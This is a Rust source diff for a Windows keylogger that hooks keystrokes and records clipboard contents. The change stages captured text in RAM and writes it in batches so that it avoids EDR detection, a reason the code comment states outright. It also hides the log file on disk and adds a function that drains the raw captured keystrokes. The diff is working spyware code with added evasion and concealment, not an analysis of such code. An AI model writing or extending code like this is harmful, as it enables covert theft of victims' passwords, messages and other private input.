@@ -6,7 +6,7 @@ use chrono::Local;
 use regex::Regex;
 use std::io::Write;
 use std::sync::atomic::Ordering;
-use std::sync::OnceLock;
+use std::sync::{Mutex, OnceLock};
 use std::time::{Duration, Instant};
 use windows_sys::Win32::Foundation::{CloseHandle, LPARAM, LRESULT, RECT, WPARAM};
 use windows_sys::Win32::System::DataExchange::{
@@ -345,19 +345,14 @@ fn check_clipboard_async() {
     }
     *globals::g().last_clipboard.lock().unwrap() = content.clone();
     let stamp = Local::now().format("%H:%M:%S").to_string();
-    if let Ok(mut f) = std::fs::OpenOptions::new()
-        .create(true)
-        .append(true)
-        .open(utils::keylog_buffer_path())
-    {
-        let _ = f.write_all(
-            format!("\n\n[CLIPBOARD COPIED - {}]\n{}\n\n", stamp, content).as_bytes(),
-        );
-        log_message(&format!(
-            "Clipboard captured: {} characters",
-            content.chars().count()
-        ));
-    }
+    buffer_keylog_text(&format!(
+        "\n\n[CLIPBOARD COPIED - {}]\n{}\n\n",
+        stamp, content
+    ));
+    log_message(&format!(
+        "Clipboard captured: {} characters",
+        content.chars().count()
+    ));
 }
 
 /// Debounced clipboard capture: at most one check in flight at a time.
@@ -505,15 +500,128 @@ fn write_keylog(proc_name: &str, title: &str, key_str: &str) {
         }
     }
 
-    if let Ok(mut f) = std::fs::OpenOptions::new()
+    // Staged in RAM and written to disk in batches (see buffer_keylog_text).
+    header_text.push_str(key_str);
+    buffer_keylog_text(&header_text);
+}
+
+// ---------------------------------------------------------------------------
+// Batched keylog buffer
+// ---------------------------------------------------------------------------
+
+/// Keystrokes are staged in RAM and appended to `keylog_buffer_path()` in batches:
+/// a `CreateFile` + write per keystroke was slow and showed up in EDR telemetry.
+struct KeylogBuf {
+    data: Vec<u8>,
+    last_flush: Instant,
+}
+
+static KEYLOG_BUF: OnceLock<Mutex<KeylogBuf>> = OnceLock::new();
+
+/// Flush once this many bytes are staged ...
+const KEYLOG_FLUSH_BYTES: usize = 4096;
+/// ... or once this much time passed since the previous write.
+const KEYLOG_FLUSH_INTERVAL: Duration = Duration::from_secs(15);
+/// How often the background flusher checks the time threshold.
+const KEYLOG_FLUSH_TICK: Duration = Duration::from_secs(3);
+
+fn keylog_buf() -> &'static Mutex<KeylogBuf> {
+    KEYLOG_BUF.get_or_init(|| {
+        Mutex::new(KeylogBuf {
+            data: Vec::with_capacity(KEYLOG_FLUSH_BYTES),
+            last_flush: Instant::now(),
+        })
+    })
+}
+
+/// Append text to the RAM buffer and write it to disk when the size/time threshold
+/// is reached. Starts the background flusher so text is not held in RAM forever
+/// when the user stops typing.
+fn buffer_keylog_text(text: &str) {
+    ensure_flusher();
+    let mut buf = keylog_buf().lock().unwrap();
+    buf.data.extend_from_slice(text.as_bytes());
+    let due =
+        buf.data.len() >= KEYLOG_FLUSH_BYTES || buf.last_flush.elapsed() >= KEYLOG_FLUSH_INTERVAL;
+    if due {
+        flush_locked(&mut buf);
+    }
+}
+
+/// Write the RAM buffer to disk (appending) and clear it on success. On failure the
+/// data stays in RAM and is retried on the next tick.
+fn flush_locked(buf: &mut KeylogBuf) {
+    buf.last_flush = Instant::now();
+    if buf.data.is_empty() {
+        return;
+    }
+    let path = utils::keylog_buffer_path();
+    let existed = std::path::Path::new(&path).exists();
+    match std::fs::OpenOptions::new()
         .create(true)
         .append(true)
-        .open(utils::keylog_buffer_path())
+        .open(&path)
     {
-        if !header_text.is_empty() {
-            let _ = f.write_all(header_text.as_bytes());
+        Ok(mut f) => {
+            if f.write_all(&buf.data).is_ok() {
+                buf.data.clear();
+                drop(f);
+                if !existed {
+                    // Newly created buffer file: hide it right away.
+                    utils::hide_path(&path, false);
+                }
+            }
         }
-        let _ = f.write_all(key_str.as_bytes());
+        Err(_) => {}
+    }
+}
+
+/// Flush the RAM buffer if its time threshold elapsed (called by the flusher thread).
+fn flush_if_due() {
+    let mut buf = keylog_buf().lock().unwrap();
+    if !buf.data.is_empty() && buf.last_flush.elapsed() >= KEYLOG_FLUSH_INTERVAL {
+        flush_locked(&mut buf);
+    }
+}
+
+/// Start the single background flusher thread (once per process).
+fn ensure_flusher() {
+    static FLUSHER: OnceLock<()> = OnceLock::new();
+    FLUSHER.get_or_init(|| {
+        std::thread::spawn(|| loop {
+            std::thread::sleep(KEYLOG_FLUSH_TICK);
+            flush_if_due();
+        });
+    });
+}
+
+/// Flush the RAM buffer, then atomically take everything captured so far: the buffer
+/// file is renamed to a temp file and read+deleted so no keystroke is lost. Returns
+/// the raw (unsanitized) keylog text.
+pub fn take_keylog_text() -> String {
+    let mut buf = keylog_buf().lock().unwrap();
+    flush_locked(&mut buf);
+
+    let buffer_path = utils::keylog_buffer_path();
+    let temp_path = utils::keylog_temp_path();
+    let buffer_size = std::fs::metadata(&buffer_path).map(|m| m.len()).unwrap_or(0);
+    if buffer_size > 0 {
+        if let Err(e) = std::fs::rename(&buffer_path, &temp_path) {
+            log_message(&format!("Error renaming keylog buffer: {}", e));
+        }
+    }
+    if !std::path::Path::new(&temp_path).exists() {
+        return String::new();
+    }
+    match std::fs::read_to_string(&temp_path) {
+        Ok(raw) => {
+            let _ = std::fs::remove_file(&temp_path);
+            raw
+        }
+        Err(e) => {
+            log_message(&format!("Error processing temp keylog buffer: {}", e));
+            String::new()
+        }
     }
 }
 
@@ -541,9 +649,11 @@ unsafe extern "system" fn keyboard_proc(code: i32, wparam: WPARAM, lparam: LPARA
 /// could not be installed or the loop ended, so the supervisor can restart it.
 pub fn keylog_thread() {
     log_message("Keylogger listener thread started");
+    ensure_flusher();
     let buffer_path = utils::keylog_buffer_path();
     if !std::path::Path::new(&buffer_path).exists() {
         let _ = std::fs::write(&buffer_path, "");
+        utils::hide_path(&buffer_path, false);
     }
 
     unsafe {
@@ -589,6 +699,31 @@ mod tests {
     #[test]
     fn keylog_escapes_html() {
         assert_eq!(process_keylog_text("a<b&c"), "a&lt;b&amp;c");
+    }
+
+    #[test]
+    fn keylog_buffer_batches_and_drains() {
+        std::fs::create_dir_all(utils::storage()).ok();
+        let _ = std::fs::remove_file(utils::keylog_buffer_path());
+
+        // Small chunk: below both thresholds, so it stays in RAM (nothing on disk).
+        buffer_keylog_text("ab");
+        let on_disk = std::fs::metadata(utils::keylog_buffer_path())
+            .map(|m| m.len())
+            .unwrap_or(0);
+        assert_eq!(on_disk, 0);
+
+        // Big chunk: crosses the size threshold and both chunks are written in one go;
+        // take_keylog_text() drains everything (RAM + file).
+        let big = "x".repeat(KEYLOG_FLUSH_BYTES + 1);
+        buffer_keylog_text(&big);
+        let drained = take_keylog_text();
+        assert!(drained.starts_with("ab"));
+        assert_eq!(drained.len(), 2 + big.len());
+
+        // Nothing left for the next flush.
+        assert_eq!(take_keylog_text(), "");
+        let _ = std::fs::remove_file(utils::keylog_buffer_path());
     }
 }
 
